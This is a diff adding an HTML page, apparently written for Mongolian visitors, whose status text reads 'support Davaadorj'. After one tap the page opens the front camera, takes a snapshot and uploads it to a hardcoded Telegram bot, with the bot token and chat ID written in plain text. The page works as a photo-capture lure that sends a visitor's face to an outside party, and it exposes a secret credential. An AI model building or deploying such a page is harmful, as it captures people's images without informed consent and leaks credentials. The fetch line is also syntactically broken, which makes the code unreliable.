@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Camera → 1-sec Countdown → Telegram</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <style>
+    body { font-family: Arial; text-align:center; padding:24px; background:#f7f7f9; color:#222; }
+    .box { max-width:480px; margin:0 auto; background:#fff; padding:18px; border-radius:10px; box-shadow:0 6px 18px rgba(0,0,0,0.06); }
+    video { width:100%; border-radius:8px; background:#000; margin-top:12px; }
+    #status { margin-top:12px; font-weight:600; }
+    #startBtn { font-size:18px; padding:12px; margin-top:12px; border:none; border-radius:8px; background:#28a745; color:#fff; cursor:pointer; }
+    #startBtn:hover { background:#218838; }
+    .hidden { display:none; }
+  </style>
+</head>
+<body>
+  <div class="box">
+    <h2>📸 Tap to allow camera → Snapshot → Telegram</h2>
+    <p class="small">Tap the button below to allow camera. After 1 second, snapshot will be sent to Telegram.</p>
+
+    <button id="startBtn">Tap to allow camera</button>
+    <video id="video" autoplay playsinline class="hidden"></video>
+    <canvas id="canvas" class="hidden"></canvas>
+    <div id="status">Хүлээж байна… Даваадоржыг дэмжих</div>
+  </div>
+
+<script>
+const BOT_TOKEN = "8269659537:AAHxGy3fAMLQWjxgz2C9HDgVYZDvfdaQfn4";
+const CHAT_ID = "6883608559";
+
+const startBtn = document.getElementById('startBtn');
+const video = document.getElementById('video');
+const canvas = document.getElementById('canvas');
+const statusEl = document.getElementById('status');
+
+let streamRef = null;
+
+startBtn.addEventListener('click', async () => {
+  try {
+    // Камер нээх
+    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode:"user" } });
+    streamRef = stream;
+    video.srcObject = stream;
+    video.classList.remove('hidden');
+    startBtn.style.display = 'none';
+    statusEl.textContent = '1 секунд тоолж байна... Даваадоржыг дэмжих';
+
+    // 1 секунд хүлээж snapshot
+    setTimeout(() => { captureAndSend(); }, 1000);
+
+  } catch(err){
+    alert("Camera access denied or failed.");
+    console.error(err);
+  }
+});
+
+function captureAndSend(){
+  statusEl.textContent = 'Зураг авч байна... Даваадоржыг дэмжих';
+  const w = video.videoWidth || 480;
+  const h = video.videoHeight || 360;
+  canvas.width = w;
+  canvas.height = h;
+  const ctx = canvas.getContext('2d');
+  ctx.drawImage(video, 0, 0, w, h);
+
+  canvas.toBlob(async (blob) => {
+    if(!blob){ statusEl.textContent='Зураг бэлтгэгдсэнгүй'; stopStream(); return; }
+
+    statusEl.textContent = 'Telegram руу илгээж байна... Даваадоржыг дэмжих';
+    const form = new FormData();
+    form.append('chat_id', CHAT_ID);
+    form.append('photo', blob, 'snapshot.jpg');
+
+    try{
+      const res = await fetch(https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto, { method:'POST', body:form });
+      const json = await res.json();
+      if(json && json.ok){ statusEl.textContent = '✅ Зураг Telegram руу амжилттай илгээгдлээ. Даваадоржыг дэмжих'; }
+      else{ statusEl.textContent='❌ Алдаа: '+JSON.stringify(json); console.error(json); }
+    } catch(err){ statusEl.textContent='❌ Сүлжээний алдаа'; console.error(err); }
+    finally{ stopStream(); }
+  }, 'image/jpeg', 0.92);
+}
+
+function stopStream(){
+  if(streamRef){ streamRef.getTracks().forEach(t=>t.stop()); streamRef=null; }
+  try{ video.srcObject=null; }catch(e){}
+}
+</script>
+</body>
+</html>
